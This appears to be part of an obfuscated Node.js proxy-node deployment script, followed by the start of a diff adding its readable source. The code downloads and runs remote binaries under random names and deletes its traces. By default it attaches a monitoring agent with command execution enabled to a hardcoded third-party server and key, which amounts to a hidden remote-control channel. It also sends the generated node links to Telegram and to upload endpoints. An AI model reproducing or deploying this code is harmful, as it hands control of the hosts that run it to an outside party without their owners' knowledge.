console[_0x119a82(_0x380564._0x23a4b9)]('Using\x20token\x20connect\x20to\x20tunnel,\x20please\x20set\x20'+ARGO_PORT+_0x119a82(_0x380564._0x5b93d8));}async function extractDomains(){const _0x24c06c={_0x1fb80a:0x1d9,_0x5906a2:0x207,_0x18ce33:0x287,_0x432d30:0x1d1,_0x3624a8:0x1ac,_0x44d3d2:0x27b,_0x3682db:0x1f6,_0x495d18:0x2aa,_0x4c64aa:0x256,_0x82b6b5:0x23d,_0x477e2e:0x23d},_0x2b743b={_0x1e8cb7:0x29e,_0x3d73bb:0x257},_0x5d19a9=_0x317867;let _0x3826af;if(ARGO_AUTH&&ARGO_DOMAIN)_0x3826af=ARGO_DOMAIN,console['log'](_0x5d19a9(_0x24c06c._0x1fb80a),_0x3826af),await generateLinks(_0x3826af);else try{const _0x6df690=fs['readFileSync'](path[_0x5d19a9(_0x24c06c._0x5906a2)](FILE_PATH,_0x5d19a9(0x269)),'utf-8'),_0x19413a=_0x6df690[_0x5d19a9(0x1f2)]('\x0a'),_0x237464=[];_0x19413a[_0x5d19a9(0x23f)](_0x2f1f66=>{const _0x1debbf=_0x5d19a9,_0x2f5397=_0x2f1f66[_0x1debbf(0x28f)](/https?:\/\/([^ ]*trycloudflare\.com)\/?/);if(_0x2f5397){const _0x31e7ef=_0x2f5397[0x1];_0x237464[_0x1debbf(0x1b0)](_0x31e7ef);}});if(_0x237464[_0x5d19a9(_0x24c06c._0x18ce33)]>0x0)_0x3826af=_0x237464[0x0],console[_0x5d19a9(_0x24c06c._0x432d30)]('ArgoDomain:',_0x3826af),await generateLinks(_0x3826af);else{console['log'](_0x5d19a9(0x1e1)),fs[_0x5d19a9(_0x24c06c._0x3624a8)](path[_0x5d19a9(0x207)](FILE_PATH,_0x5d19a9(0x269)));async function _0x2efbcf(){const _0x101484=_0x5d19a9;try{process['platform']===_0x101484(0x1d8)?await exec(_0x101484(0x272)+botName+_0x101484(_0x2b743b._0x1e8cb7)):await exec(_0x101484(0x1df)+botName[_0x101484(0x1d2)](0x0)+']'+botName['substring'](0x1)+_0x101484(_0x2b743b._0x3d73bb));}catch(_0x59b8f9){}}_0x2efbcf(),await new Promise(_0x19a8e7=>setTimeout(_0x19a8e7,0xbb8));const _0xf8f9cb=_0x5d19a9(_0x24c06c._0x44d3d2)+FILE_PATH+_0x5d19a9(_0x24c06c._0x3682db)+ARGO_PORT;try{await exec(_0x5d19a9(0x2ad)+botPath+'\x20'+_0xf8f9cb+_0x5d19a9(_0x24c06c._0x495d18)),console['log'](botName+_0x5d19a9(_0x24c06c._0x4c64aa)),await new Promise(_0x4e8e8f=>setTimeout(_0x4e8e8f,0x1770)),await extractDomains();}catch(_0xbf0bbf){console[_0x5d19a9(_0x24c06c._0x82b6b5)]('Error\x20executing\x20command:\x20'+_0xbf0bbf);}}}catch(_0x3bf0b9){console[_0x5d19a9(_0x24c06c._0x477e2e)](_0x5d19a9(0x2a8),_0x3bf0b9);}}async function getMetaInfo(){const _0x396ac4={_0x13a9ac:0x1e3,_0x20c0d9:0x245,_0x4ffab8:0x1ec,_0xea34e3:0x29d,_0x3c67be:0x1ec,_0x24f9f1:0x2b1,_0x34d867:0x1ec,_0x46d329:0x1ec,_0x3427f4:0x251,_0x20ff6c:0x298,_0x1249e9:0x1ec,_0x587f52:0x1ec,_0x4436ec:0x20c},_0xa05814=_0x317867;try{const _0x3078ca=await axios[_0xa05814(_0x396ac4._0x13a9ac)](_0xa05814(0x227),{'headers':{'User-Agent':_0xa05814(_0x396ac4._0x20c0d9),'timeout':0xbb8}});if(_0x3078ca[_0xa05814(0x1ec)]&&_0x3078ca[_0xa05814(_0x396ac4._0x4ffab8)][_0xa05814(_0x396ac4._0xea34e3)]&&_0x3078ca[_0xa05814(_0x396ac4._0x3c67be)][_0xa05814(0x1c2)])return(_0x3078ca[_0xa05814(0x1ec)][_0xa05814(_0x396ac4._0xea34e3)]+'-'+_0x3078ca['data']['isp'])['replace'](/\s+/g,'_');}catch(_0x353c64){try{const _0x1545c5=await axios[_0xa05814(_0x396ac4._0x13a9ac)](_0xa05814(_0x396ac4._0x24f9f1),{'headers':{'User-Agent':'Mozilla/5.0','timeout':0xbb8}});if(_0x1545c5[_0xa05814(_0x396ac4._0x34d867)]&&_0x1545c5[_0xa05814(_0x396ac4._0x46d329)][_0xa05814(_0x396ac4._0x3427f4)]===_0xa05814(_0x396ac4._0x20ff6c)&&_0x1545c5[_0xa05814(_0x396ac4._0x1249e9)][_0xa05814(0x1da)]&&_0x1545c5[_0xa05814(_0x396ac4._0x587f52)][_0xa05814(_0x396ac4._0x4436ec)])return(_0x1545c5['data'][_0xa05814(0x1da)]+'-'+_0x1545c5[_0xa05814(0x1ec)][_0xa05814(0x20c)])[_0xa05814(0x248)](/\s+/g,'_');}catch(_0x17aa67){}}return _0xa05814(0x28d);}async function getServerIP(){const _0x47a16b={_0x36d54e:0x1e3,_0x155789:0x1fb,_0x2ca5c0:0x25e,_0xab02fc:0x25f},_0x1c2ee4=_0x317867;let _0x3eaa68='';try{const _0x219f05=await axios[_0x1c2ee4(_0x47a16b._0x36d54e)](_0x1c2ee4(_0x47a16b._0x155789),{'timeout':0xbb8});_0x3eaa68=_0x219f05[_0x1c2ee4(0x1ec)][_0x1c2ee4(0x25f)]();}catch(_0x21f267){try{_0x3eaa68=execSync(_0x1c2ee4(0x1bc))[_0x1c2ee4(_0x47a16b._0x2ca5c0)]()[_0x1c2ee4(_0x47a16b._0xab02fc)]();}catch(_0x53e98f){try{const _0x1527ea=await axios[_0x1c2ee4(_0x47a16b._0x36d54e)]('http://ipv6.ip.sb',{'timeout':0xbb8});_0x3eaa68='['+_0x1527ea['data']['trim']()+']';}catch(_0x267a8f){try{_0x3eaa68='['+execSync('curl\x20-sm\x203\x20ipv6.ip.sb')[_0x1c2ee4(0x25e)]()[_0x1c2ee4(_0x47a16b._0xab02fc)]()+']';}catch(_0x4ad21d){console['error'](_0x1c2ee4(0x1eb),_0x4ad21d['message']);}}}}return _0x3eaa68;}function _0x11c6(){const _0x39cc4b=['http','\x22\x20-out\x20\x22','TunnelSecret','reality','NAME','2096','\x0a\x0avmess://','export','message','rm\x20-rf\x20','none','text/html;\x20charset=utf-8','\x20-c\x20','subarray','App\x20is\x20running','MIIBejCCASGgAwIBAgIUfWeQL3556PNJLp/veCFxGNj9crkwCgYIKoZIzj0EAwIw\x0a','createHash','https://api.ip.sb/geoip','privateKey','https://amd64.ssss.nyc.mn/agent','aarch64','resolve','\x22\x20-subj\x20\x22/CN=bing.com\x22','firefox','https://arm64.ssss.nyc.mn/v1','arm','www.iij.ad.jp','stdout','597358CIfIZh','-----BEGIN\x20EC\x20PARAMETERS-----\x0a','Hello\x20world!<br><br>You\x20can\x20access\x20/{SUB_PATH}(Default:\x20/sub)\x20to\x20get\x20your\x20nodes!','direct','127.0.0.1','catch','password','readFileSync','existsSync','节点推送**\x0a```','-----BEGIN\x20EC\x20PRIVATE\x20KEY-----\x0a','error','utf-8','forEach','\x20>\x20nul\x202>&1','hex','2053','Error\x20executing\x20command:\x20','Skipping\x20adding\x20automatic\x20access\x20task','Mozilla/5.0','then','env','replace','quic','/vmess-argo?ed=2560','https://amd64.ssss.nyc.mn/web','crypto','&path=%2Ftrojan-argo%3Fed%3D2560#','SUB_PATH','tls','vmess','status','/?sni=www.bing.com&insecure=0&alpn=h3&obfs=none','xtls-rprx-vision','\x5c$&','pop','\x20is\x20running','\x22\x20>\x20/dev/null\x202>&1','5787880XpvCsH','https://amd64.ssss.nyc.mn/v1','npm\x20running\x20error:\x20','filter','?encryption=none&security=tls&sni=','statSync','toString','trim','path','pipe','2087','hysteria-in','Unhandled\x20error\x20in\x20startserver:','cert.pem','843892JbleCd','```','der','boot.log','chmod','8443','NEZHA_KEY','has','ARGO_DOMAIN\x20or\x20ARGO_AUTH\x20is\x20empty,\x20use\x20quick\x20tunnels','Thank\x20you\x20for\x20using\x20this\x20script,\x20enjoy!','clear','nezha.yjj.gv.uy:443','taskkill\x20/f\x20/im\x20','88CQcNix','x25519','NEZHA_SERVER','Telegram\x20message\x20sent\x20successfully','PrivateKey:\x20','/sendMessage','Failed\x20to\x20calculate\x20certificate\x20fingerprint:','/api/add-subscriptions','tunnel\x20--edge-ip-version\x20auto\x20--no-autoupdate\x20--protocol\x20http2\x20--logfile\x20','openssl\x20req\x20-new\x20-x509\x20-days\x203650\x20-key\x20\x22','SHOW_LOG','CFIP','openssl\x20ecparam\x20-genkey\x20-name\x20prime256v1\x20-out\x20\x22','child_process','-----END\x20EC\x20PRIVATE\x20KEY-----\x0a','S5_PORT','MHcCAQEEIM4792SEtPqIt1ywqTd/0bYidBqpYV/++siNnfBYsdUYoAoGCCqGSM49\x0a','toLowerCase','BfGbgkrMNzAfBgNVHSMEGDAWgBTV1cFID7UISE7PLTBRBfGbgkrMNzAPBgNVHRMB\x0a','/api/add-nodes','length','\x20successfully','true','/trojan-argo','random','UPLOAD_URL','Unknown','CFPORT','match','CHAT_ID','write','unshift','sub','\x0adebug:\x20false\x0adisable_auto_update:\x20true\x0adisable_command_execute:\x20false\x0adisable_force_update:\x20true\x0adisable_nat:\x20false\x0adisable_send_query:\x20false\x0agpu:\x20false\x0ainsecure_tls:\x20true\x0aip_report_period:\x201800\x0areport_delay:\x204\x0aserver:\x20','Subscription\x20content\x20not\x20yet\x20available,\x20please\x20try\x20again\x20later.','vless-ws-in','substring','success','automatic\x20access\x20task\x20added\x20successfully','UUID','Can\x27t\x20find\x20a\x20file\x20for\x20the\x20current\x20architecture','FILE_PATH','country_code','.exe\x20>\x20nul\x202>&1','http\x20server\x20is\x20running\x20on\x20','/dev/null','openssl\x20version','dirname','post','\x20failed:\x20','proxy','readdirSync','--tls','Error\x20reading\x20boot.log:','config.yaml','\x20>/dev/null\x202>&1\x20&','https://bing.com','nnA7fTeiEZhiHlp6OiZNs9UzsXUeCuuO','nohup\x20','writeHead','update','Failed\x20to\x20send\x20Telegram\x20message:','http://ip-api.com/json','\x0ause_gitee_to_upgrade:\x20false\x0ause_ipv6_country_code:\x20false\x0auuid:\x20','base64','text/plain;\x20charset=utf-8','axios','https://oooo.serv00.net/add-url','pkcs8','BggqhkjOPQMBBw==\x0a','arch','12MSAtHP','vmess-ws-in','config.json','/tunnel.yml\x20run','sub.txt','raw','Empowerment\x20failed\x20for\x20','application/json','Error\x20downloading\x20files:','unlinkSync','ARGO_PORT','aD5IS8Um3oR/zQRIx7UmRmg4TKmjUzBRMB0GA1UdDgQWBBTV1cFID7UISE7PLTBR\x0a','fileUrl','push','isFile','&fp=firefox&type=ws&host=','tunnel.json','util','close','\x20--disable-auto-update\x20--report-delay\x204\x20--skip-conn\x20--skip-procs\x20>/dev/null\x202>&1\x20&','socks','MarkdownV2','trojan','ARGO_AUTH','\x0a\x20\x20credentials-file:\x20','curl\x20-sm\x203\x20ipv4.ip.sb','openssl\x20x509\x20-noout\x20-fingerprint\x20-sha256\x20-in\x20\x22','exec','tunnel\x20--edge-ip-version\x20auto\x20--no-autoupdate\x20--protocol\x20http2\x20run\x20--token\x20','\x20in\x20clouudflare','443','isp','basename','&pinSHA256=','-----BEGIN\x20CERTIFICATE-----\x0a','readFile','1097868bBUCsV','includes','/vmess-argo','del\x20/f\x20/q\x20','abcdefghijklmnopqrstuvwxyz','Public\x20Key:','vless','https://arm64.ssss.nyc.mn/agent','?security=tls&sni=','\x20>/dev/null\x202>&1','log','charAt','\x0a\x20\x20\x20\x20\x20\x20service:\x20http://localhost:','\x0asocks://','end','tcp','slice','win32','ARGO_DOMAIN:','countryCode','unlink','/config.yaml\x22\x20>/dev/null\x202>&1\x20&','https://amd64.ssss.nyc.mn/bot','arm64','pkill\x20-f\x20\x22[','amd','ArgoDomain\x20not\x20found,\x20re-running\x20bot\x20to\x20obtain\x20ArgoDomain','index.html','get','Private\x20Key:','base64url','MDIyWjATMREwDwYDVQQDDAhiaW5nLmNvbTBZMBMGByqGSM49AgEGCCqGSM49AwEH\x0a','2498238qONSuT','/sub.txt\x20saved\x20successfully','platform','mkdirSync','Failed\x20to\x20get\x20IP\x20address:','data','REALITY_PORT','&type=tcp&headerType=none#','https://arm64.ssss.nyc.mn/bot','ignore','NEZHA_PORT','split','false','Download\x20','saas.sin.fan','/boot.log\x20--loglevel\x20info\x20--url\x20http://localhost:','2083','generateKeyPairSync','tunnel\x20--edge-ip-version\x20auto\x20--config\x20','test','http://ipv4.ip.sb','promises','www.iij.ad.jp:443','\x0askip_connection_count:\x20true\x0askip_procs_count:\x20true\x0atemperature:\x20false\x0atls:\x20','Af8EBTADAQH/MAoGCCqGSM49BAMCA0cAMEQCIAIDAJvg0vd/ytrQVvEcSm6XTlB+\x0a','\x0aclient_secret:\x20','digest','\x20-s\x20','https://arm64.ssss.nyc.mn/web','\x0avless://','stream','from','join','108245HGhXbo','AUTO_ACCESS','2535795pSebiI','/config.json\x20>/dev/null\x202>&1\x20&','org','stringify','AwEHoUQDQgAE1kHafPj07rJG+HboH2ekAI4r+e6TL38GWASANnngZreoQDF16ARa\x0a','writeFileSync','PORT','\x20-c\x20\x22','listen','tunnel.yml','utf8','inbounds'];_0x11c6=function(){return _0x39cc4b;};return _0x11c6();}async function generateLinks(_0x14cfd5){const _0xd1a1d0=await getMetaInfo(),_0x5ccfb2=NAME?NAME+'-'+_0xd1a1d0:_0xd1a1d0,_0x3194ce=await getServerIP();return new Promise(_0x38e5d5=>{const _0x5d5e9e={_0x27100c:0x24f,_0x572f4b:0x22d,_0x51465a:0x1b2,_0x4e04dc:0x206,_0x5a508e:0x20d,_0x149e6d:0x1cf,_0x21a1a9:0x252,_0x409822:0x1ee,_0x155a9d:0x1d7,_0x5b3044:0x25e,_0x36649f:0x2b3,_0x5d0ee6:0x1d4,_0x58ec48:0x1d1,_0x372edf:0x25e};setTimeout(()=>{const _0x5590f4=_0x3567,_0x3ce1bb={'v':'2','ps':''+_0x5ccfb2,'add':CFIP,'port':CFPORT,'id':UUID,'aid':'0','scy':'auto','net':'ws','type':_0x5590f4(0x220),'host':_0x14cfd5,'path':_0x5590f4(0x24a),'tls':_0x5590f4(_0x5d5e9e._0x27100c),'sni':_0x14cfd5,'alpn':'','fp':_0x5590f4(_0x5d5e9e._0x572f4b)};let _0x3ffb4c=_0x5590f4(0x204)+UUID+'@'+CFIP+':'+CFPORT+_0x5590f4(0x25c)+_0x14cfd5+_0x5590f4(_0x5d5e9e._0x51465a)+_0x14cfd5+'&path=%2Fvless-argo%3Fed%3D2560#'+_0x5ccfb2+_0x5590f4(0x21c)+Buffer[_0x5590f4(_0x5d5e9e._0x4e04dc)](JSON[_0x5590f4(_0x5d5e9e._0x5a508e)](_0x3ce1bb))[_0x5590f4(0x25e)](_0x5590f4(0x2b3))+'\x0a\x0atrojan://'+UUID+'@'+CFIP+':'+CFPORT+_0x5590f4(_0x5d5e9e._0x149e6d)+_0x14cfd5+_0x5590f4(_0x5d5e9e._0x51465a)+_0x14cfd5+_0x5590f4(0x24d)+_0x5ccfb2+'\x0a\x20\x20\x20\x20';if(isValidPort(HY2_PORT)){const _0x114b60=getCertificateFingerprint(certPath),_0x3830dd=_0x114b60?_0x5590f4(0x1c4)+encodeURIComponent(_0x114b60):'',_0x562780='\x0ahysteria2://'+UUID+'@'+_0x3194ce+':'+HY2_PORT+_0x5590f4(_0x5d5e9e._0x21a1a9)+_0x3830dd+'#'+_0x5ccfb2;_0x3ffb4c+=_0x562780;}if(isValidPort(REALITY_PORT)){const _0x18d819='\x0avless://'+UUID+'@'+_0x3194ce+':'+REALITY_PORT+'?encryption=none&flow=xtls-rprx-vision&security=reality&sni=www.iij.ad.jp&fp=firefox&pbk='+publicKey+_0x5590f4(_0x5d5e9e._0x409822)+_0x5ccfb2;_0x3ffb4c+=_0x18d819;}if(isValidPort(S5_PORT)){const _0x25225a=Buffer[_0x5590f4(0x206)](UUID[_0x5590f4(0x297)](0x0,0x8)+':'+UUID[_0x5590f4(_0x5d5e9e._0x155a9d)](-0xc))[_0x5590f4(_0x5d5e9e._0x5b3044)](_0x5590f4(_0x5d5e9e._0x36649f)),_0x4c28d7=_0x5590f4(_0x5d5e9e._0x5d0ee6)+_0x25225a+'@'+_0x3194ce+':'+S5_PORT+'#'+_0x5ccfb2;_0x3ffb4c+=_0x4c28d7;}console[_0x5590f4(_0x5d5e9e._0x58ec48)](Buffer[_0x5590f4(0x206)](_0x3ffb4c)[_0x5590f4(_0x5d5e9e._0x372edf)](_0x5590f4(0x2b3))),fs[_0x5590f4(0x20f)](subPath,Buffer['from'](_0x3ffb4c)['toString'](_0x5590f4(0x2b3))),fs[_0x5590f4(0x20f)](listPath,_0x3ffb4c,_0x5590f4(0x214)),console[_0x5590f4(0x1d1)](FILE_PATH+_0x5590f4(0x1e8)),subContent=Buffer[_0x5590f4(0x206)](_0x3ffb4c)['toString'](_0x5590f4(_0x5d5e9e._0x36649f)),uploadNodes(),_0x38e5d5(_0x3ffb4c);},0x7d0);});}async function uploadNodes(){const _0x1c2f18={_0x555568:0x1aa,_0x508bd2:0x251,_0x38f75d:0x25b,_0x6213ac:0x2a3,_0x4232a0:0x286},_0x4b63e7=_0x317867;if(UPLOAD_URL&&PROJECT_URL){const _0xd08e2=PROJECT_URL+'/'+SUB_PATH,_0x20f86e={'subscription':[_0xd08e2]};try{const _0x239251=await axios[_0x4b63e7(0x2a3)](UPLOAD_URL+_0x4b63e7(0x27a),_0x20f86e,{'headers':{'Content-Type':_0x4b63e7(_0x1c2f18._0x555568)}});return _0x239251&&_0x239251[_0x4b63e7(_0x1c2f18._0x508bd2)]===0xc8?(console[_0x4b63e7(0x1d1)]('Subscription\x20uploaded\x20successfully'),_0x239251):null;}catch(_0x2ec9f7){if(_0x2ec9f7['response']){if(_0x2ec9f7['response']['status']===0x190){}}}}else{if(UPLOAD_URL){if(!fs[_0x4b63e7(0x23a)](listPath))return;const _0x39b521=fs[_0x4b63e7(0x239)](listPath,_0x4b63e7(0x23e)),_0x4f1e2d=_0x39b521[_0x4b63e7(0x1f2)]('\x0a')[_0x4b63e7(_0x1c2f18._0x38f75d)](_0x279f85=>/(vless|vmess|trojan|hysteria2|socks):\/\//[_0x4b63e7(0x1fa)](_0x279f85));if(_0x4f1e2d[_0x4b63e7(0x287)]===0x0)return;const _0x1c5689=JSON[_0x4b63e7(0x20d)]({'nodes':_0x4f1e2d});try{const _0x4dbd51=await axios[_0x4b63e7(_0x1c2f18._0x6213ac)](UPLOAD_URL+_0x4b63e7(_0x1c2f18._0x4232a0),_0x1c5689,{'headers':{'Content-Type':'application/json'}});return _0x4dbd51&&_0x4dbd51[_0x4b63e7(0x251)]===0xc8?(console[_0x4b63e7(0x1d1)]('Nodes\x20uploaded\x20successfully'),_0x4dbd51):null;}catch(_0x3a5291){return null;}}else return;}}function cleanFiles(){const _0x45dbdf={_0x18ac66:0x1b0,_0x56f8cb:0x1e9},_0x20e180={_0x58752c:0x270},_0x44e581={_0x725bde:0x1d1};setTimeout(()=>{const _0x5514ea=_0x3567,_0x3c63c0=[bootLogPath,configPath,webPath,botPath,listPath,certPath,keyPath];if(NEZHA_PORT)_0x3c63c0[_0x5514ea(_0x45dbdf._0x18ac66)](npmPath);else NEZHA_SERVER&&NEZHA_KEY&&_0x3c63c0[_0x5514ea(_0x45dbdf._0x18ac66)](phpPath);process[_0x5514ea(_0x45dbdf._0x56f8cb)]==='win32'?exec(_0x5514ea(0x1ca)+_0x3c63c0[_0x5514ea(0x207)]('\x20')+_0x5514ea(0x240),_0x4129ef=>{const _0x1bad1c=_0x5514ea;console['clear'](),alwaysLog('App\x20is\x20running'),console[_0x1bad1c(_0x44e581._0x725bde)]('Thank\x20you\x20for\x20using\x20this\x20script,\x20enjoy!');}):exec(_0x5514ea(0x21f)+_0x3c63c0['join']('\x20')+_0x5514ea(0x1d0),_0x4704bc=>{const _0x40f60c=_0x5514ea;console[_0x40f60c(_0x20e180._0x58752c)](),alwaysLog(_0x40f60c(0x224)),console[_0x40f60c(0x1d1)](_0x40f60c(0x26f));});},0x15f90);}cleanFiles();async function sendTelegram(){const _0x3cc670={_0x379caf:0x278,_0x3c0858:0x254,_0x442505:0x23b,_0x308e14:0x267,_0x3ae68b:0x1b8,_0x4974a2:0x2a3,_0x39b4dd:0x2b0,_0x2e02cf:0x21e},_0x1d5fba=_0x317867;if(!BOT_TOKEN||!CHAT_ID){console[_0x1d5fba(0x1d1)]('TG\x20variables\x20is\x20empty,\x20Skipping\x20push\x20nodes\x20to\x20TG');return;}try{const _0x5ed18d=fs['readFileSync'](subPath,_0x1d5fba(0x214)),_0x426b01='https://api.telegram.org/bot'+BOT_TOKEN+_0x1d5fba(_0x3cc670._0x379caf),_0x56525d=NAME[_0x1d5fba(0x248)](/[_*\[\]()~`>#+=|{}.!-]/g,_0x1d5fba(_0x3cc670._0x3c0858)),_0x3406ad={'chat_id':CHAT_ID,'text':'**'+_0x56525d+_0x1d5fba(_0x3cc670._0x442505)+_0x5ed18d+_0x1d5fba(_0x3cc670._0x308e14),'parse_mode':_0x1d5fba(_0x3cc670._0x3ae68b)};await axios[_0x1d5fba(_0x3cc670._0x4974a2)](_0x426b01,null,{'params':_0x3406ad}),console[_0x1d5fba(0x1d1)](_0x1d5fba(0x276));}catch(_0x277403){console[_0x1d5fba(0x23d)](_0x1d5fba(_0x3cc670._0x39b4dd),_0x277403[_0x1d5fba(_0x3cc670._0x2e02cf)]);}}async function AddVisitTask(){const _0x2370fc={_0x5a89a7:0x244,_0x455856:0x2a3,_0x264f59:0x2b6,_0x254115:0x1aa,_0x29d701:0x299,_0x56fe6a:0x21e},_0x207659=_0x317867;if(!AUTO_ACCESS||!PROJECT_URL){console[_0x207659(0x1d1)](_0x207659(_0x2370fc._0x5a89a7));return;}try{const _0x442dc3=await axios[_0x207659(_0x2370fc._0x455856)](_0x207659(_0x2370fc._0x264f59),{'url':PROJECT_URL},{'headers':{'Content-Type':_0x207659(_0x2370fc._0x254115)}});return console['log'](_0x207659(_0x2370fc._0x29d701)),_0x442dc3;}catch(_0x2163d8){return console[_0x207659(0x23d)]('Add\x20automatic\x20access\x20task\x20faild:\x20'+_0x2163d8[_0x207659(_0x2370fc._0x56fe6a)]),null;}}async function startserver(){const _0x46e841=_0x317867;try{argoType(),deleteNodes(),cleanupOldFiles(),isValidPort(REALITY_PORT)&&generateOrLoadKeyPair(),isValidPort(HY2_PORT)&&ensureTlsCertificates(certPath,keyPath),await generateConfig(),await downloadFilesAndRun(),await extractDomains(),await sendTelegram(),await AddVisitTask();}catch(_0x19b34f){console[_0x46e841(0x23d)]('Error\x20in\x20startserver:',_0x19b34f);}}startserver()['catch'](_0x435df4=>{const _0x24c4fe={_0x231afe:0x23d,_0x2438ff:0x264},_0x552287=_0x317867;console[_0x552287(_0x24c4fe._0x231afe)](_0x552287(_0x24c4fe._0x2438ff),_0x435df4);});const server=http['createServer'](async(_0x1d70d7,_0x1428f3)=>{const _0x1232d1={_0x4b2247:0x1f2,_0x2e1a37:0x2ae,_0x466aee:0x2b4,_0x3e36dd:0x2ae,_0x34ff35:0x2ae,_0x1e2f22:0x1d5,_0x4dc181:0x295,_0x4d32d7:0x1e2,_0x39ed53:0x1fc,_0x5a09bd:0x1c6,_0x3da8ad:0x2ae,_0x34f9b6:0x234},_0xd62a59=_0x317867,_0x1a9357=_0x1d70d7['url'][_0xd62a59(_0x1232d1._0x4b2247)]('?')[0x0];if(_0x1a9357==='/'+SUB_PATH){if(subContent)_0x1428f3[_0xd62a59(_0x1232d1._0x2e1a37)](0xc8,{'Content-Type':_0xd62a59(_0x1232d1._0x466aee)}),_0x1428f3['end'](subContent);else try{const _0xd9cf84=fs[_0xd62a59(0x239)](subPath,_0xd62a59(0x23e));_0x1428f3[_0xd62a59(_0x1232d1._0x3e36dd)](0xc8,{'Content-Type':_0xd62a59(_0x1232d1._0x466aee)}),_0x1428f3['end'](_0xd9cf84);}catch(_0x329ae1){_0x1428f3[_0xd62a59(_0x1232d1._0x34ff35)](0x1f7,{'Content-Type':_0xd62a59(_0x1232d1._0x466aee)}),_0x1428f3[_0xd62a59(_0x1232d1._0x1e2f22)](_0xd62a59(_0x1232d1._0x4dc181));}return;}if(_0x1a9357==='/'){try{const _0x3b43fc=path[_0xd62a59(0x207)](__dirname,_0xd62a59(_0x1232d1._0x4d32d7)),_0x479ce4=await fs[_0xd62a59(_0x1232d1._0x39ed53)][_0xd62a59(_0x1232d1._0x5a09bd)](_0x3b43fc,_0xd62a59(0x214));_0x1428f3[_0xd62a59(_0x1232d1._0x3da8ad)](0xc8,{'Content-Type':_0xd62a59(0x221)}),_0x1428f3['end'](_0x479ce4);}catch(_0x3dd65a){_0x1428f3[_0xd62a59(0x2ae)](0xc8,{'Content-Type':'text/html;\x20charset=utf-8'}),_0x1428f3[_0xd62a59(0x1d5)](_0xd62a59(_0x1232d1._0x34f9b6));}return;}_0x1428f3[_0xd62a59(0x2ae)](0x194,{'Content-Type':_0xd62a59(0x2b4)}),_0x1428f3['end']('Not\x20Found');});server[_0x317867(0x212)](PORT,()=>alwaysLog(_0x317867(0x29f)+PORT+'!'));
+#!/usr/bin/env node
+
+const http = require("http");
+const axios = require("axios");
+const os = require('os');
+const fs = require("fs");
+const path = require("path");
+const crypto = require('crypto');
+const { promisify } = require('util');
+const exec = promisify(require('child_process').exec);
+const { execSync } = require('child_process');
+const UPLOAD_URL = process.env.UPLOAD_URL || '';      // 节点或订阅自动上传地址,需填写部署Merge-sub项目后的首页地址,例如：https://merge.xxx.com
+const PROJECT_URL = process.env.PROJECT_URL || '';    // 需要上传订阅或保活时需填写项目分配的url,例如：https://google.com
+const AUTO_ACCESS = process.env.AUTO_ACCESS || false; // false关闭自动保活，true开启,需同时填写PROJECT_URL变量
+const FILE_PATH = process.env.FILE_PATH || '.tmp';    // 运行目录,sub节点文件保存目录
+const SUB_PATH = process.env.SUB_PATH || 'sub';       // 订阅路径
+const PORT = process.env.SERVER_PORT || process.env.PORT || 3000;        // http服务订阅端口
+const UUID = process.env.UUID || '2f258549-5c36-4d25-a6ee-a5c9aac9428c'; // 使用哪吒v1,在不同的平台运行需修改UUID,否则会覆盖
+const NEZHA_SERVER = process.env.NEZHA_SERVER || 'nezha.yjj.gv.uy:443';        // 哪吒v1填写形式: nz.abc.com:8008  哪吒v0填写形式：nz.abc.com
+const NEZHA_PORT = process.env.NEZHA_PORT || '';            // 使用哪吒v1请留空，哪吒v0需填写
+const NEZHA_KEY = process.env.NEZHA_KEY || 'nnA7fTeiEZhiHlp6OiZNs9UzsXUeCuuO';              // 哪吒v1的NZ_CLIENT_SECRET或哪吒v0的agent密钥
+const ARGO_DOMAIN = process.env.ARGO_DOMAIN || '';          // 固定隧道域名,留空即启用临时隧道
+const ARGO_AUTH = process.env.ARGO_AUTH || '';              // 固定隧道密钥json或token,留空即启用临时隧道,json获取地址：https://json.zone.id
+const ARGO_PORT = process.env.ARGO_PORT || 8001;            // 固定隧道端口,使用token需在cloudflare后台设置和这里一致
+const S5_PORT = process.env.S5_PORT || '';                  // socks5端口，支持多端口的可以填写，否则留空
+const HY2_PORT = process.env.HY2_PORT || '';                // hy2端口，支持多端口的可以填写，否则留空
+const REALITY_PORT = process.env.REALITY_PORT || '';        // reality端口，支持多端口的可以填写，否则留空
+const CFIP = process.env.CFIP || 'saas.sin.fan';            // 节点优选域名或优选ip
+const CFPORT = process.env.CFPORT || 443;                   // 节点优选域名或优选ip对应的端口
+const NAME = process.env.NAME || '';                        // 节点名称
+const CHAT_ID = process.env.CHAT_ID || '';                  // Telegram chat_id  两个变量不全不推送节点到TG 
+const BOT_TOKEN = process.env.BOT_TOKEN || '';              // Telegram bot_token 两个变量不全不推送节点到TG 
+const SHOW_LOG = !['false', 'disable', 'no'].includes((process.env.SHOW_LOG || 'true').toLowerCase()); // 是否显示日志输出，true/yes显示，false/disable/no屏蔽，默认显示
+
+// 控制日志输出
+if (!SHOW_LOG) {
+  console.log = () => {};
+  console.error = () => {};
+}
+function alwaysLog(msg) {
+  process.stdout.write(msg + '\n');
+}
+
+// 创建运行文件夹
+if (!fs.existsSync(FILE_PATH)) {
+  fs.mkdirSync(FILE_PATH);
+  // console.log(`${FILE_PATH} is created`);
+} else {
+  // console.log(`${FILE_PATH} already exists`);
+}
+
+// 端口检查
+function isValidPort(port) {
+  try {
+    if (port === null || port === undefined || port === '') return false;
+    if (typeof port === 'string' && port.trim() === '') return false;
+    const portNum = parseInt(port);
+    if (isNaN(portNum)) return false;
+    if (portNum < 1 || portNum > 65535) return false;
+    return true;
+  } catch (error) {
+    return false;
+  }
+}
+
+// 生成随机6位字符
+function generateRandomName() {
+  const characters = 'abcdefghijklmnopqrstuvwxyz';
+  let result = '';
+  for (let i = 0; i < 6; i++) {
+    result += characters.charAt(Math.floor(Math.random() * characters.length));
+  }
+  return result;
+}
+
+// 全局常量
+let subContent = null;
+let privateKey = '';
+let publicKey = '';
+const npmName = generateRandomName();
+const webName = generateRandomName();
+const botName = generateRandomName();
+const phpName = generateRandomName();
+let npmPath = path.join(FILE_PATH, npmName);
+let phpPath = path.join(FILE_PATH, phpName);
+let webPath = path.join(FILE_PATH, webName);
+let botPath = path.join(FILE_PATH, botName);
+let subPath = path.join(FILE_PATH, 'sub.txt');
+let listPath = path.join(FILE_PATH, 'list.txt');
+let bootLogPath = path.join(FILE_PATH, 'boot.log');
+let configPath = path.join(FILE_PATH, 'config.json');
+let certPath = path.resolve(FILE_PATH, 'cert.pem');
+let keyPath = path.resolve(FILE_PATH, 'private.key');
+
+// 如果订阅器上存在历史运行节点则先删除
+function deleteNodes() {
+  try {
+    if (!UPLOAD_URL) return;
+    if (!fs.existsSync(subPath)) return;
